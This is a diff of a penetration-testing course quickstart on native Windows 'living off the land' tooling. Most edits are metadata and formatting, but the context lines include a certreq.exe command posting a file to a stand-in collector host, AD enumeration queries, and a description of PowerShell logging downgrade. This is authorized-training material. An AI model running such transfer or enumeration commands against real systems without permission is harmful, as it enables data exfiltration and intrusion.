@@ -2,12 +2,12 @@
 id: EXT-011-STUDENT
 title: EXT-011 Living-off-the-Land Windows Native Tooling Student Quickstart
 type: course-extension-student-quickstart
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [student]
 export: include
-last_reviewed: 2026-08-17
+last_reviewed: 2026-09-23
 tags: [course-extension, windows, living-off-the-land, powershell, active-directory, student]
 extension: EXT-011-living-off-the-land-windows-native
 delivery_required: false
@@ -19,6 +19,11 @@ student_execution_boundary: approved-course-scope
 cadre_controlled_components: 
   - native-file-transfer-controls
   - broad-ad-query-control
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-09-23
 ---
 
 # EXT-011 — Living-off-the-Land Windows Native Tooling
@@ -27,7 +32,7 @@ cadre_controlled_components:
 
 This extension may or may not be delivered live. It is still included in the student package as a standalone self-study guide for approved lab, cyber-range, or explicitly authorized environments.
 
-Do not treat optional extension material as authorization to test public systems, production services, third-party infrastructure, personal accounts, real credentials, customer data, or unassigned networks. Replace placeholders only with instructor-approved or rules-of-engagement-approved values, and stop if scope, identity, routing, data handling, or monitoring expectations are unclear.
+Do not treat optional extension material as authorization to test public systems, production services, third-party infrastructure, personal accounts, real credentials, customer data, or unassigned networks. Use authorized workflows or rules-of-engagement-approved values, and stop if scope, identity, routing, data handling, or monitoring expectations are unclear.
 
 > [!important] Student package standard
 > Course extensions are optional for live delivery but intentionally detailed for student export. Use this guide as post-course reference material only inside approved environments and with the same evidence, cleanup, and authorization discipline used during the course.
@@ -43,7 +48,7 @@ Do not treat optional extension material as authorization to test public systems
 > [!warning] Authorized-use boundary
 > Native tooling does not mean automatically authorized. Querying AD broadly, reviewing shares, inspecting sessions, transferring files, or collecting system state can still generate sensitive evidence and operational noise. Keep all activity inside the approved rules of engagement, test window, account scope, and data-handling requirements.
 
----
+***
 
 ## Where this course extension fits
 
@@ -56,7 +61,7 @@ The phrase “living off the land” is commonly associated with using available
 > [!important] Methodology reminder
 > Native commands are not automatically safer, quieter, or less sensitive than third-party tools. Some native commands are heavily monitored, and some can produce large amounts of domain, host, or user data. Use them deliberately, record what was run, and validate findings instead of copying broad command output into reports.
 
----
+***
 
 ## Living-off-the-land quick navigation
 
@@ -144,7 +149,7 @@ mindmap
 
 Use this map as the decision layer for the course extension. Start on the left with context and scope, then move only into the branch that answers the current assessment question. For example, use host and network context before assuming domain reachability, use domain context before running broad AD queries, and use file movement only when an approved staging path exists. The strongest LOTL workflow is not the one with the most commands; it is the one that produces the smallest reliable evidence set needed to support the finding.
 
----
+***
 ## Operating model
 
 Use this workflow when beginning from a Windows host:
@@ -200,7 +205,7 @@ whoami /priv
 > [!note] Transcript limitations
 > A transcript is useful for accountability and report traceability, but it is not a complete activity log. GUI tools, CMD output not launched from the transcripted session, and some native tools may require separate screenshots, exports, or notes.
 
----
+***
 
 ## PowerShell and shell readiness
 
@@ -233,7 +238,7 @@ Assessment value:
 > [!warning] Do not downgrade or weaken logging
 > Some older training material discusses **PowerShell downgrade** techniques. In practice, this means intentionally starting an older PowerShell engine, such as PowerShell 2.0, instead of the normal installed version such as PowerShell 5.1, because older engines lack modern logging features such as Script Block Logging. A typical downgrade attempt would involve launching `powershell.exe` with a legacy-version argument to force an older runtime. Do not run or practice that technique in this course extension. Treat logging as part of the environment and stay aligned with the rules of engagement. If the client has enabled PowerShell logging, that is expected enterprise visibility, not a control to work around. For this course, students should understand what downgrade behavior means conceptually so they can recognize and report it, not use it to reduce monitoring.
 
----
+***
 
 ## Host baseline
 
@@ -317,7 +322,7 @@ Assessment value:
 - supports later service-permission review in [[06-resources/course-extensions/EXT-008-local-enum-and-share-discovery/01-student-quickstart|EXT-008-local-enum-and-share-discovery]];
 - helps identify whether the host is a workstation, jump host, server, or administrative machine.
 
----
+***
 
 ## Network baseline
 
@@ -377,7 +382,7 @@ Assessment value:
 > [!note] Scanning discipline
 > Native connectivity checks are not a substitute for an approved scanning plan. Keep checks targeted to known hosts, known domain controllers, or explicitly approved ranges.
 
----
+***
 
 ## Domain context without RSAT
 
@@ -430,7 +435,7 @@ Assessment value:
 > [!important] Share handling
 > Seeing a share is not authorization to recursively copy or inspect everything inside it. Follow the share-review scope, use minimal sampling, and treat discovered documents or credentials as sensitive evidence.
 
----
+***
 
 ## WMI and CIM enumeration
 
@@ -471,7 +476,7 @@ Assessment value:
 > [!warning] Command-line sensitivity
 > Process and service command lines may contain internal paths, application arguments, or secrets accidentally embedded by administrators. Store output in the approved evidence location and avoid placing raw output in the report body unless required.
 
----
+***
 
 ## Dsquery and LDAP-style filtering
 
@@ -658,7 +663,7 @@ Understanding LDAP filter building blocks helps students:
 
 > [!warning] Keep filters focused
 > LDAP filters are powerful and can return large amounts of sensitive directory data. Avoid broad all-object collection unless explicitly required by the rules of engagement. Prefer targeted filters that answer a defined assessment question, and store any exported results as sensitive evidence.
----
+***
 
 ## RSAT / Active Directory PowerShell commands
 
@@ -715,7 +720,7 @@ Assessment value:
 - helps confirm exact objects, groups, OUs, and distinguished names;
 - reduces reliance on broad third-party output when only a small proof point is needed.
 
----
+***
 
 ## Native file-transfer validation
 
@@ -789,7 +794,7 @@ certreq.exe -Post -config http://collector.corp.example:8000/ C:\Windows\Temp\lo
 > [!important] No unapproved tooling transfer
 > Do not use this section to stage offensive binaries, payloads, credential material, or client data. Use benign test files unless the lab exercise or signed rules of engagement explicitly require something else.
 
----
+***
 
 ## LOLBAS and GTFOBins references
 
@@ -808,7 +813,7 @@ Common function categories:
 
 Use these references to understand capability classes, then validate only what is in scope. Do not use LOLBAS research as a shortcut around change-control, monitoring, or approved test boundaries.
 
----
+***
 
 ## Sysinternals Suite
 
@@ -862,7 +867,7 @@ AccessChk examples for authorized local checks:
 
 Export or screenshot only the minimum required evidence. Avoid screenshots that expose unrelated usernames, command lines, file paths, or sensitive process arguments.
 
----
+***
 
 ## AD Explorer
 
@@ -896,7 +901,7 @@ Recommended evidence location:
 C:\Engagements\<Client>\Evidence\01-native-triage\07-adexplorer\
 ```
 
----
+***
 
 ## Evidence handling
 
@@ -925,7 +930,7 @@ Get-FileHash "C:\Engagements\<Client>\Evidence\01-native-triage\02-domain-contex
 > [!note] Reporting standard
 > Reports should explain what the native evidence proves. Avoid attaching full user lists, full share listings, AD snapshots, or process dumps unless the client specifically asks for them.
 
----
+***
 
 ## Cleanup
 
@@ -949,7 +954,7 @@ Cleanup actions:
 - preserve transcripts, hashes, and screenshots when evidence retention is required;
 - document commands that failed because of permissions, missing components, or network controls.
 
----
+***
 
 ## Quick reference
 
@@ -997,7 +1002,7 @@ dsquery * -filter "(userAccountControl:1.2.840.113556.1.4.803:=8192)" -limit 5 -
 Get-FileHash C:\Windows\Temp\lotl-transfer-test.txt -Algorithm SHA256
 ```
 
----
+***
 
 ## Sources
 
